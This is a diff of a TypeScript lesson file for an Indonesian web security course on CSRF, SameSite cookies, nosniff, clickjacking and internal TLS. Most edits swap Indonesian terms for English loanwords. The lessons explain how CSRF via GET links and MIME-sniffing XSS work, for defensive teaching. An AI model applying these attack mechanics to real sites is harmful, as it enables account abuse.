+        'Bentuk itu juga menjelaskan kenapa aturan "aksi yang mengubah data tidak boleh lewat `GET`" berdiri di daftar pertahanan CSRF. Selain karena tag gambar, link `GET` ikut tersimpan di riwayat browser, ikut di-cache, dan bisa dipicu ulang oleh crawler yang membuka setiap link di sebuah halaman.',
       ),
       p(
         'Perhatikan penyerang **tidak pernah membaca** respons bank, dan memang tidak perlu. Same-Origin Policy tetap menahan pembacaannya, tetapi transfernya sudah terjadi. Inilah alasan CSRF disebut serangan tulis, dan alasan CORS tidak melindungimu dari serangan ini.',
@@ -2119,7 +2119,7 @@ export const lessons: LessonDraft[] = [
         [
           [
             '`Strict`',
-            'Hanya bila permintaan berasal dari situs yang sama, termasuk saat mengeklik tautan dari situs lain',
+            'Hanya bila permintaan berasal dari situs yang sama, termasuk saat mengeklik link dari situs lain',
             'Aksi sangat sensitif seperti panel admin dan perbankan',
           ],
           [
@@ -2135,16 +2135,16 @@ export const lessons: LessonDraft[] = [
         ],
       ),
       p(
-        'Nilai `Lax` menahan serangan pada contoh di atas, karena pengiriman form `POST` dari situs lain bukan navigasi `GET`. Yang tetap diizinkan `Lax` adalah korban mengeklik tautan biasa menuju situsmu lalu tampil dalam keadaan login, dan itu memang perilaku yang diinginkan hampir semua situs.',
+        'Nilai `Lax` menahan serangan pada contoh di atas, karena pengiriman form `POST` dari situs lain bukan navigasi `GET`. Yang tetap diizinkan `Lax` adalah korban mengeklik link biasa menuju situsmu lalu tampil dalam keadaan login, dan itu memang perilaku yang diinginkan hampir semua situs.',
       ),
       p(
-        'Istilah navigasi teratas di baris tabel perlu dijelaskan karena menentukan batasnya. Yang dimaksud adalah perpindahan seluruh halaman, misalnya pengguna mengeklik tautan lalu address bar ikut berubah. Permintaan yang lahir di dalam halaman tanpa memindahkannya, seperti pengiriman form lewat JavaScript, pemuatan gambar, atau panggilan `fetch`, tidak termasuk kategori itu.',
+        'Istilah navigasi teratas di baris tabel perlu dijelaskan karena menentukan batasnya. Yang dimaksud adalah perpindahan seluruh halaman, misalnya pengguna mengeklik link lalu address bar ikut berubah. Permintaan yang lahir di dalam halaman tanpa memindahkannya, seperti pengiriman form lewat JavaScript, pemuatan gambar, atau panggilan `fetch`, tidak termasuk kategori itu.',
       ),
       p(
-        'Karena batas itulah `Lax` cukup untuk sebagian besar kasus. Serangan CSRF selalu berupa permintaan yang dipicu dari dalam halaman penyerang tanpa memindahkan korban ke situsmu, sebab memindahkan korban justru membuat serangannya terlihat. Yang tersisa di luar jangkauan `Lax` adalah tautan `GET` yang mengubah data, dan itu sudah ditutup aturan sebelumnya.',
+        'Karena batas itulah `Lax` cukup untuk sebagian besar kasus. Serangan CSRF selalu berupa permintaan yang dipicu dari dalam halaman penyerang tanpa memindahkan korban ke situsmu, sebab memindahkan korban justru membuat serangannya terlihat. Yang tersisa di luar jangkauan `Lax` adalah link `GET` yang mengubah data, dan itu sudah ditutup aturan sebelumnya.',
       ),
       p(
-        'Nilai `Strict` menutup lebih rapat, tetapi harganya terasa oleh pengguna. Ketika seseorang mengeklik tautan situsmu dari email atau chat, halaman yang terbuka akan tampak belum login, karena cookienya sengaja tidak dikirim. Karena itu `Strict` biasanya dipakai untuk cookie tambahan yang menjaga aksi sensitif, bukan untuk cookie sesi utama.',
+        'Nilai `Strict` menutup lebih rapat, tetapi harganya terasa oleh pengguna. Ketika seseorang mengeklik link situsmu dari email atau chat, halaman yang terbuka akan tampak belum login, karena cookienya sengaja tidak dikirim. Karena itu `Strict` biasanya dipakai untuk cookie tambahan yang menjaga aksi sensitif, bukan untuk cookie sesi utama.',
       ),
       code(
         'js',
@@ -2285,7 +2285,7 @@ export const lessons: LessonDraft[] = [
 
       h2('Studi kasus di project nyata'),
       p(
-        'CSRF bekerja karena peramban menyertakan cookie **secara otomatis** ke situs pemiliknya, tanpa peduli halaman mana yang memicu permintaannya. Yang menentukan seberapa besar celahnya adalah atribut `SameSite`, dan batas yang ditariknya bisa diukur persis.',
+        'CSRF bekerja karena browser menyertakan cookie **secara otomatis** ke situs pemiliknya, tanpa peduli halaman mana yang memicu permintaannya. Yang menentukan seberapa besar celahnya adalah atribut `SameSite`, dan batas yang ditariknya bisa diukur persis.',
       ),
       code(
         'text',
@@ -2313,10 +2313,10 @@ export const lessons: LessonDraft[] = [
         },
       ),
       p(
-        'Hasil itu mengubah cara memahami CSRF dibanding tutorial lama. Serangan klasik berupa formulir tersembunyi yang mengirim `POST` sudah tidak bekerja pada cookie ber-`SameSite=Lax`, dan itu berarti **cookie bawaan peramban hari ini sudah menutup bentuk yang paling sering diajarkan**.',
+        'Hasil itu mengubah cara memahami CSRF dibanding tutorial lama. Serangan klasik berupa formulir tersembunyi yang mengirim `POST` sudah tidak bekerja pada cookie ber-`SameSite=Lax`, dan itu berarti **cookie bawaan browser hari ini sudah menutup bentuk yang paling sering diajarkan**.',
       ),
       p(
-        'Yang **tidak** tertutup adalah baris terakhir tabel, yaitu navigasi teratas. Bila ada endpoint yang mengubah keadaan lewat `GET`, satu tautan sudah cukup.',
+        'Yang **tidak** tertutup adalah baris terakhir tabel, yaitu navigasi teratas. Bila ada endpoint yang mengubah keadaan lewat `GET`, satu link sudah cukup.',
       ),
       code(
         'text',
@@ -2382,7 +2382,7 @@ export const lessons: LessonDraft[] = [
         1. SameSite=None tanpa Secure
 
            Diukur: cookienya TIDAK PERNAH terpasang di Chrome 149.
-           Konsol peramban:
+           Konsol browser:
              This attempt to set a cookie via a Set-Cookie header was
              blocked because it had the "SameSite=None" attribute but
              did not have the "Secure" attribute.
@@ -2435,7 +2435,7 @@ export const lessons: LessonDraft[] = [
 
         function berasalDariSendiri(req: Request) {
           const origin = req.headers.get('Origin');
-          // Header Origin DIKIRIM peramban pada semua permintaan yang
+          // Header Origin DIKIRIM browser pada semua permintaan yang
           // mengubah keadaan, dan TIDAK BISA dipalsukan oleh JavaScript.
           if (origin) return ORIGIN_SENDIRI.has(origin);
           // Tidak ada Origin sama sekali: tolak untuk metode yang mengubah.
@@ -2457,8 +2457,8 @@ export const lessons: LessonDraft[] = [
         [
           [
             'Membuat endpoint `GET` yang mengubah keadaan',
-            'Lebih gampang ditaruh di tautan',
-            'Diukur, navigasi teratas lintas situs TETAP membawa cookie meski `SameSite=Lax`. Satu tautan cukup',
+            'Lebih gampang ditaruh di link',
+            'Diukur, navigasi teratas lintas situs TETAP membawa cookie meski `SameSite=Lax`. Satu link cukup',
           ],
           [
             'Memasang token CSRF pada API bearer tanpa cookie',
@@ -2488,7 +2488,7 @@ export const lessons: LessonDraft[] = [
         ],
       ),
       p(
-        'Baris kelima adalah pertukaran yang paling sering salah dinilai. Memindahkan token dari cookie ke `localStorage` memang menghilangkan CSRF, dan sekaligus menghapus satu-satunya perlindungan yang bekerja ketika XSS terjadi. Cookie `HttpOnly` yang dipasangkan dengan `SameSite=Lax` dan pemeriksaan `Origin` menutup kedua sisi sekaligus, dan itulah sebabnya ia tetap menjadi pilihan bawaan untuk aplikasi web yang dibuka di peramban.',
+        'Baris kelima adalah pertukaran yang paling sering salah dinilai. Memindahkan token dari cookie ke `localStorage` memang menghilangkan CSRF, dan sekaligus menghapus satu-satunya perlindungan yang bekerja ketika XSS terjadi. Cookie `HttpOnly` yang dipasangkan dengan `SameSite=Lax` dan pemeriksaan `Origin` menutup kedua sisi sekaligus, dan itulah sebabnya ia tetap menjadi pilihan bawaan untuk aplikasi web yang dibuka di browser.',
       ),
       references(
         {
@@ -2511,7 +2511,7 @@ export const lessons: LessonDraft[] = [
         },
         {
           label: 'CSRF Protection',
-          href: 'https://laravel.com/docs/12.x/csrf',
+          href: 'https://laravel.com/docs/13.x/csrf',
           source: 'Laravel',
           note: 'Cara kerja `@csrf` dan middleware yang memeriksanya.',
         },
@@ -2551,7 +2551,7 @@ export const lessons: LessonDraft[] = [
         {
           term: 'MIME sniffing',
           meaning:
-            'Kebiasaan lama browser menebak jenis sebuah berkas dari isinya ketika header `Content-Type` terasa tidak cocok. Berbahaya karena berkas yang kamu sajikan sebagai teks biasa bisa ditebak sebagai HTML lalu dieksekusi. Ditutup dengan header `X-Content-Type-Options: nosniff`.',
+            'Kebiasaan lama browser menebak jenis sebuah file dari isinya ketika header `Content-Type` terasa tidak cocok. Berbahaya karena file yang kamu sajikan sebagai teks biasa bisa ditebak sebagai HTML lalu dieksekusi. Ditutup dengan header `X-Content-Type-Options: nosniff`.',
         },
         {
           term: '`Referrer-Policy`',
@@ -2613,7 +2613,7 @@ export const lessons: LessonDraft[] = [
           [
             '`X-Content-Type-Options`',
             '`nosniff`',
-            'Berkas unggahan yang ditebak sebagai HTML lalu dieksekusi',
+            'File unggahan yang ditebak sebagai HTML lalu dieksekusi',
           ],
           [
             '`Referrer-Policy`',
@@ -2634,13 +2634,13 @@ export const lessons: LessonDraft[] = [
         ],
       ),
       p(
-        'Baris kedua layak dijelaskan karena akibatnya sering diremehkan. Tanpa `nosniff`, sebuah berkas yang diunggah pengguna dan kamu sajikan sebagai `text/plain` bisa ditebak browser sebagai HTML karena isinya diawali tag. Begitu ditebak sebagai HTML, skrip di dalamnya berjalan di origin situsmu, sehingga unggahan berkas berubah menjadi XSS tersimpan.',
+        'Baris kedua layak dijelaskan karena akibatnya sering diremehkan. Tanpa `nosniff`, sebuah file yang diunggah pengguna dan kamu sajikan sebagai `text/plain` bisa ditebak browser sebagai HTML karena isinya diawali tag. Begitu ditebak sebagai HTML, skrip di dalamnya berjalan di origin situsmu, sehingga unggahan file berubah menjadi XSS tersimpan.',
       ),
       p(
-        'Urutan kejadiannya begini. Pengguna mengunggah berkas bernama `catatan.txt` yang isinya diawali `<script>...</script>`, servermu menyajikannya dengan `Content-Type: text/plain`, lalu browser lama melihat isinya lebih mirip HTML daripada teks biasa dan memutuskan menampilkannya sebagai HTML. Sejak saat itu skrip di dalamnya berjalan di origin situsmu, dengan akses penuh ke cookie yang tidak bertanda `HttpOnly` dan ke seluruh API-mu atas nama korban.',
+        'Urutan kejadiannya begini. Pengguna mengunggah file bernama `catatan.txt` yang isinya diawali `<script>...</script>`, servermu menyajikannya dengan `Content-Type: text/plain`, lalu browser lama melihat isinya lebih mirip HTML daripada teks biasa dan memutuskan menampilkannya sebagai HTML. Sejak saat itu skrip di dalamnya berjalan di origin situsmu, dengan akses penuh ke cookie yang tidak bertanda `HttpOnly` dan ke seluruh API-mu atas nama korban.',
       ),
       p(
-        'Header `nosniff` menghapus keputusan itu dari tangan browser. Isinya berbunyi bahwa jenis yang kamu sebutkan adalah jenis yang berlaku, tanpa tebakan. Biaya memasangnya nol untuk aplikasi yang menyebutkan `Content-Type` dengan benar, dan satu-satunya hal yang berhenti bekerja adalah kebiasaan lama menyajikan berkas dengan jenis yang salah lalu berharap browser membetulkannya.',
+        'Header `nosniff` menghapus keputusan itu dari tangan browser. Isinya berbunyi bahwa jenis yang kamu sebutkan adalah jenis yang berlaku, tanpa tebakan. Biaya memasangnya nol untuk aplikasi yang menyebutkan `Content-Type` dengan benar, dan satu-satunya hal yang berhenti bekerja adalah kebiasaan lama menyajikan file dengan jenis yang salah lalu berharap browser membetulkannya.',
       ),
 
       p(
@@ -2732,14 +2732,14 @@ export const lessons: LessonDraft[] = [
       p(
         'Clickjacking bekerja dengan cara yang berbeda dari serangan lain di bab ini. Tidak ada kode yang disuntikkan dan tidak ada permintaan yang dipalsukan. Yang dilakukan penyerang hanyalah memuat halamanmu di dalam bingkai, menutupinya dengan lapisan miliknya, dan membiarkan pengguna mengklik tombolmu tanpa tahu.',
       ),
-      p('Pertahanannya satu baris, dan efeknya bisa dilihat langsung di peramban.'),
+      p('Pertahanannya satu baris, dan efeknya bisa dilihat langsung di browser.'),
       code(
         'text',
         `
         Diukur sungguhan di Chrome 149. Halaman penyerang memuat dua
         iframe ke situs korban, satu tanpa proteksi dan satu dengan.
 
-        Konsol peramban:
+        Konsol browser:
           Framing 'http://127.0.0.1:3997/' violates the following
           Content Security Policy directive: "frame-ancestors 'none'".
           The request has been blocked.
@@ -2769,13 +2769,13 @@ export const lessons: LessonDraft[] = [
           ],
           [
             '`ALLOW-FROM`',
-            'Tidak didukung peramban modern mana pun',
+            'Tidak didukung browser modern mana pun',
             'Digantikan daftar origin yang memang bekerja',
           ],
-          ['Bila keduanya ada', 'Diabaikan peramban modern', '`frame-ancestors` yang menang'],
+          ['Bila keduanya ada', 'Diabaikan browser modern', '`frame-ancestors` yang menang'],
           [
             'Kapan tetap dipasang',
-            'Untuk peramban sangat lama',
+            'Untuk browser sangat lama',
             'Ini yang utama. Tulis keduanya, dengan nilai yang konsisten',
           ],
         ],
@@ -2809,7 +2809,7 @@ export const lessons: LessonDraft[] = [
         `,
       ),
       p(
-        '`Referrer-Policy` pantas dijelaskan sendiri karena akibatnya paling sering tidak disadari. Tanpa kebijakan, URL halaman asal ikut terkirim ke setiap situs yang ditautkan, dan URL itu sering mengandung id pesanan, kata pencarian, atau bahkan token setel-ulang sandi.',
+        '`Referrer-Policy` pantas dijelaskan sendiri karena akibatnya paling sering tidak disadari. Tanpa kebijakan, URL halaman asal ikut terkirim ke setiap situs yang ditautkan, dan URL itu sering mengandung id pesanan, kata pencarian, atau bahkan token setel-ulang password.',
       ),
 
       h2('Saat error-nya muncul'),
@@ -2820,7 +2820,7 @@ export const lessons: LessonDraft[] = [
         'text',
         `
         Gejalanya bingkai putih kosong, dan pesannya HANYA di konsol
-        peramban halaman induk:
+        browser halaman induk:
 
           Refused to display 'https://app.contoh.id/' in a frame because
           it set 'X-Frame-Options' to 'deny'.
@@ -2867,7 +2867,7 @@ export const lessons: LessonDraft[] = [
         X-Frame-Options: SAMEORIGIN
         Content-Security-Policy: frame-ancestors *
 
-        Peramban modern mengabaikan X-Frame-Options ketika
+        Browser modern mengabaikan X-Frame-Options ketika
         frame-ancestors ada, jadi yang berlaku adalah yang PERMISIF.
         Halamannya bisa dibingkai siapa saja, dan pemindai keamanan
         sederhana tetap melaporkan "X-Frame-Options terpasang".
@@ -2889,7 +2889,7 @@ export const lessons: LessonDraft[] = [
           [
             'Memakai `ALLOW-FROM` untuk mengizinkan mitra',
             'Ada di dokumentasi lama',
-            'Tidak didukung peramban modern mana pun. Pakai `frame-ancestors` dengan daftar origin',
+            'Tidak didukung browser modern mana pun. Pakai `frame-ancestors` dengan daftar origin',
           ],
           [
             'Mematikan proteksi saat pratinjau CMS ikut mati',
@@ -3036,7 +3036,7 @@ export const lessons: LessonDraft[] = [
         'Contoh konkretnya begini. Aplikasi Express dengan `connect-redis` menyimpan seluruh isi sesi di Redis, dan isi itu biasanya memuat id pengguna, peran, dan kadang data profil. Kalau koneksi ke Redis berjalan tanpa enkripsi di jaringan yang sama dengan layanan lain, siapa pun yang bisa menyadap jaringan itu memperoleh daftar sesi aktif yang bisa langsung dipakai menyamar sebagai penggunamu.',
       ),
       p(
-        'Antrean pekerjaan punya masalah yang sebangun. Payload job sering memuat alamat email penerima, isi notifikasi, dan kadang token sekali pakai untuk tautan verifikasi. Semua itu melintas sebagai teks biasa bila koneksi ke antrean tidak dienkripsi, dan tidak ada satu pun bagian aplikasi yang akan memberi tahumu bahwa hal itu sedang terjadi.',
+        'Antrean pekerjaan punya masalah yang sebangun. Payload job sering memuat alamat email penerima, isi notifikasi, dan kadang token sekali pakai untuk link verifikasi. Semua itu melintas sebagai teks biasa bila koneksi ke antrean tidak dienkripsi, dan tidak ada satu pun bagian aplikasi yang akan memberi tahumu bahwa hal itu sedang terjadi.',
       ),
       p(
         'Alasan ruas kedua dan ketiga sering dibiarkan terbuka selalu sama, yaitu anggapan bahwa jaringan internal sudah aman. Anggapan itulah yang ditolak zero trust. Satu container yang disusupi, satu akun VPN yang bocor, atau satu kesalahan konfigurasi jaringan sudah cukup untuk menempatkan penyerang di dalam jaringan yang dianggap aman itu.',
@@ -3129,7 +3129,7 @@ export const lessons: LessonDraft[] = [
 
       h2('Studi kasus di project nyata'),
       p(
-        'Kalimat "kami sudah memakai HTTPS" hampir selalu berarti satu hop saja terenkripsi, yaitu antara peramban dan penyeimbang beban terdepan. Hop sesudahnya, yaitu ke aplikasi, ke basis data, dan ke layanan internal, sering masih polos.',
+        'Kalimat "kami sudah memakai HTTPS" hampir selalu berarti satu hop saja terenkripsi, yaitu antara browser dan load balancer terdepan. Hop sesudahnya, yaitu ke aplikasi, ke basis data, dan ke layanan internal, sering masih polos.',
       ),
       p(
         'Alasan hop internal sering tidak dienkripsi biasanya bukan keputusan melainkan kebiasaan, dan bentuknya sangat khas.',
@@ -3241,12 +3241,12 @@ export const lessons: LessonDraft[] = [
         `
         1. Aplikasi di belakang proxy salah membaca protokol
 
-           Peramban -> HTTPS -> proxy -> HTTP -> aplikasi
+           Browser -> HTTPS -> proxy -> HTTP -> aplikasi
 
            Aplikasi melihat req.protocol === 'http', lalu:
              - cookie Secure TIDAK dipasang
              - pengalihan dibuat ke http://
-             - URL absolut di surel memakai http://
+             - URL absolut di email memakai http://
 
            Menutupnya: percayai X-Forwarded-Proto dari proxy yang memang
            milikmu (di Express: app.set('trust proxy', 1)), dan JANGAN
